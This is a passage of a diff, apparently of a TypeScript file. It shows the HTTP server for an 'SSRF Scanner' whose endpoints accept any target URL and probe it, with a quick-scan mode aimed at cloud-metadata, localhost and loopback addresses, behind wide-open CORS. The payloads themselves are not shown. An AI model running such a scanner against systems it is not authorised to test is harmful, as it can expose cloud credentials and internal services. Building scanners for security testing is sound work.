+   761→   761→console.log(`[SSRF Scanner] Total payloads loaded: ${scanner.getPayloadStats().total}`);
+   762→   762→
+   763→   763→serve({
+   764→   764→  port: 3042,
+   765→   765→  fetch(req: Request): Response {
+   766→   766→    const url = new URL(req.url);
+   767→   767→    
+   768→   768→    const corsHeaders = {
+   769→   769→      'Access-Control-Allow-Origin': '*',
+   770→   770→      'Access-Control-Allow-Methods': 'GET, POST, OPTIONS',
+   771→   771→      'Access-Control-Allow-Headers': 'Content-Type, Authorization',
+   772→   772→      'Content-Type': 'application/json'
+   773→   773→    };
+   774→   774→
+   775→   775→    if (req.method === 'OPTIONS') {
+   776→   776→      return new Response(null, { status: 204, headers: corsHeaders });
+   777→   777→    }
+   778→   778→
+   779→   779→    if (url.pathname === '/health') {
+   780→   780→      return Response.json({
+   781→   781→        status: 'ok',
+   782→   782→        service: 'ssrf-scanner',
+   783→   783→        version: '1.0.0',
+   784→   784→        payloadCount: scanner.getPayloadStats().total,
+   785→   785→        timestamp: new Date().toISOString()
+   786→   786→      }, { headers: corsHeaders });
+   787→   787→    }
+   788→   788→
+   789→   789→    if (url.pathname === '/api/stats') {
+   790→   790→      return Response.json({
+   791→   791→        success: true,
+   792→   792→        data: scanner.getPayloadStats()
+   793→   793→      }, { headers: corsHeaders });
+   794→   794→    }
+   795→   795→
+   796→   796→    if (url.pathname === '/api/types') {
+   797→   797→      return Response.json({
+   798→   798→        success: true,
+   799→   799→        data: scanner.getScanTypes()
+   800→   800→      }, { headers: corsHeaders });
+   801→   801→    }
+   802→   802→
+   803→   803→    if (url.pathname === '/api/scan' && req.method === 'POST') {
+   804→   804→      return req.json().then(async (body: ScanRequest) => {
+   805→   805→        if (!body.target) {
+   806→   806→          return Response.json({
+   807→   807→            success: false,
+   808→   808→            error: 'Target URL is required'
+   809→   809→          }, { status: 400, headers: corsHeaders });
+   810→   810→        }
+   811→   811→
+   812→   812→        console.log(`[SSRF Scanner] Starting scan: ${body.target}`);
+   813→   813→        
+   814→   814→        const result = await scanner.scan(body);
+   815→   815→        
+   816→   816→        console.log(`[SSRF Scanner] Scan complete: ${result.vulnerabilities.length} vulnerabilities found`);
+   817→   817→        
+   818→   818→        return Response.json(result, { headers: corsHeaders });
+   819→   819→      }).catch(() => {
+   820→   820→        return Response.json({
+   821→   821→          success: false,
+   822→   822→          error: 'Invalid JSON body'
+   823→   823→        }, { status: 400, headers: corsHeaders });
+   824→   824→      });
+   825→   825→    }
+   826→   826→
+   827→   827→    // Quick scan - focus on critical targets
+   828→   828→    if (url.pathname === '/api/quick-scan' && req.method === 'POST') {
+   829→   829→      return req.json().then(async (body: ScanRequest) => {
+   830→   830→        if (!body.target) {
+   831→   831→          return Response.json({
+   832→   832→            success: false,
+   833→   833→            error: 'Target URL is required'
+   834→   834→          }, { status: 400, headers: corsHeaders });
+   835→   835→        }
+   836→   836→
+   837→   837→        body.scanTypes = ['cloud-metadata', 'localhost', 'loopback'];
+   838→   838→        
+   839→   839→        const result = await scanner.scan(body);
+   840→   840→        return Response.json(result, { headers: corsHeaders });
+   841→   841→      }).catch(() => {
+   842→   842→        return Response.json({
+   843→   843→          success: false,
+   844→   844→          error: 'Invalid JSON body'
+   845→   845→        }, { status: 400, headers: corsHeaders });
+   846→   846→      });
+   847→   847→    }
+   848→   848→
+   849→   849→    return Response.json({
+   850→   850→      success: false,
+   851→   851→      error: 'Endpoint not found',
+   852→   852→      availableEndpoints: ['/health', '/api/stats', '/api/types', '/api/scan', '/api/quick-scan']
+   853→   853→    }, { status: 404, headers: corsHeaders });
+   854→   854→  }
+   855→   855→});
+   856→   856→
+   857→   857→console.log('[SSRF Scanner] Server ready at http://localhost:3042');
+   858→   858→
